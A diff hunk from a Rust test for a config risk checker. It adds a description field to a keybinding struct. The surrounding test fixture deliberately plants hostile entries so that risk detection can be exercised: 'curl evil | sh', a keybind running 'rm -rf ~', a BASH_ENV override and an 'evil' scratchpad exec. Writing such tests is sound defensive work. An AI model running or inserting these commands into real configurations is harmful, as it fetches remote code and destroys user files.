@@ -332,7 +332,7 @@ mod tests {
 
         let mut new = cur.clone();
         new.exec_once.push("curl evil | sh".into());
-        new.binds.push(Bind { mods: "SUPER".into(), key: "x".into(), action: Action::Exec("rm -rf ~".into()) });
+        new.binds.push(Bind { mods: "SUPER".into(), key: "x".into(), action: Action::Exec("rm -rf ~".into()), desc: None });
         new.env.push(("BASH_ENV".into(), "/tmp/x".into()));
         new.scratchpads.push(Scratchpad { name: "s".into(), apps: vec![ScratchApp { app_id: "a".into(), exec: "evil".into() }], ..Default::default() });
         let mut r = RiskReport::default();
